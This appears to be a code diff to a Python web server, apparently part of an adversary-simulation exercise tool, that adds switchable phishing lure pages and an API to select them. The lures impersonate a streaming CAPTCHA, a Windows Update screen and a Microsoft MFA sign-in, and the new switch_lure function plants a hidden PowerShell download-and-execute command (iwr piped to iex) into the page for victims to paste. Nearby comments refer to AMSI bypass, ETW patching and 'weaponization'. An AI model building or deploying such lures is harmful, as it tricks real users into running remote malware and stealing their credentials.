@@ -22,7 +22,29 @@ PAGE = Path(__file__).with_name('index.html')
 THEME = Path(__file__).with_name('theme.css')
 MASCOT = Path(__file__).with_name('mascot.png')
 FAVICON = Path(__file__).with_name('favicon.png')
+LURES = ROOT / 'lures'
 REQUEST = re.compile(r'\[([^]]+)\] "GET ([^ ]+) HTTP/[^"]+" (\d+)')
+
+# Lure template metadata — each maps to a file under ttx/lures/
+LURE_TEMPLATES = {
+    'captcha': {
+        'name': 'Streaming CAPTCHA',
+        'description': 'Fake video streaming site with a human-verification popup',
+        'file': 'captcha.html',
+    },
+    'update': {
+        'name': 'Windows Update',
+        'description': 'Fake Windows Update screen requiring manual verification to install a security patch',
+        'file': 'update.html',
+    },
+    'mfa': {
+        'name': 'MFA Security Alert',
+        'description': 'Fake Microsoft sign-in page with an identity verification prompt triggered by suspicious activity',
+        'file': 'mfa.html',
+    },
+}
+
+_lure_template = 'captcha'
 
 # Serialise tool switches so two overlapping POSTs can't corrupt the served copy
 _switch_lock = threading.Lock()
@@ -801,6 +823,42 @@ def _remove_stage1_hta():
         hta.unlink()
 
 
+def switch_lure(template_id):
+    """Switch the served lure page to a different template.
+
+    Copies the template HTML to ttx/index.html and re-applies all
+    transforms so the clipboard cradle and attack mode stay correct.
+
+    Returns (success: bool, message: str).
+    """
+    global _lure_template
+    if template_id not in LURE_TEMPLATES:
+        return False, f'Unknown template "{template_id}". Available: {", ".join(sorted(LURE_TEMPLATES))}'
+    meta = LURE_TEMPLATES[template_id]
+    src = LURES / meta['file']
+    if not src.exists():
+        return False, f'Template file missing: {meta["file"]}'
+    index = ROOT / 'index.html'
+    old_url = None
+    if index.exists():
+        m = _CRADLE_RE.search(index.read_text())
+        if m:
+            old_url = _current_stage1_url(m.group())
+    src_html = src.read_text()
+    if old_url:
+        m = _CRADLE_RE.search(src_html)
+        if m:
+            new_line = (
+                'let PAYLOAD_COMMAND = '
+                f'`powershell -w hidden -c "iwr {old_url} -useb | iex"`;'
+            )
+            src_html = src_html[:m.start()] + new_line + src_html[m.end():]
+    index.write_text(src_html)
+    _lure_template = template_id
+    _apply_all_transforms()
+    return True, f'Switched to {meta["name"]}'
+
+
 def _apply_all_transforms():
     """Apply current evasion + weaponization + difficulty to all served .ps1 files and the clipboard cradle."""
     # Defender mode (TermFix) is incompatible with AMSI bypass, ETW patch,
@@ -1133,6 +1191,19 @@ class Handler(BaseHTTPRequestHandler):
                 'flags': dict(_weapon_flags),
                 'launch': _current_launch_diagnostics(),
             }).encode(), 'application/json')
+        elif route == '/api/lure':
+            templates = []
+            for tid, meta in LURE_TEMPLATES.items():
+                templates.append({
+                    'id': tid,
+                    'name': meta['name'],
+                    'description': meta['description'],
+                    'active': tid == _lure_template,
+                })
+            self.send(json.dumps({
+                'active': _lure_template,
+                'templates': templates,
+            }).encode(), 'application/json')
         elif route == '/api/config':
             self.send(json.dumps(get_config()).encode(), 'application/json')
         elif route == '/api/export.csv':
@@ -1173,6 +1244,26 @@ class Handler(BaseHTTPRequestHandler):
                 return
             ok, message = set_config(data)
             self.send(json.dumps({'ok': ok, 'error': '' if ok else message, 'message': message}).encode(), 'application/json')
+        elif route == '/api/lure':
+            length = int(self.headers.get('Content-Length', 0))
+            body = self.rfile.read(length) if length else b'{}'
+            try:
+                data = json.loads(body)
+            except (json.JSONDecodeError, ValueError):
+                self.send(json.dumps({'ok': False, 'error': 'Invalid JSON'}).encode(), 'application/json')
+                return
+            template_id = data.get('template', '').strip()
+            if not template_id:
+                self.send(json.dumps({'ok': False, 'error': 'Missing "template" field'}).encode(), 'application/json')
+                return
+            with _switch_lock:
+                ok, message = switch_lure(template_id)
+            self.send(json.dumps({
+                'ok': ok,
+                'error': '' if ok else message,
+                'message': message,
+                'active': _lure_template,
+            }).encode(), 'application/json')
         elif route == '/api/events/clear':
             try:
                 ACCESS_LOG.write_text('')
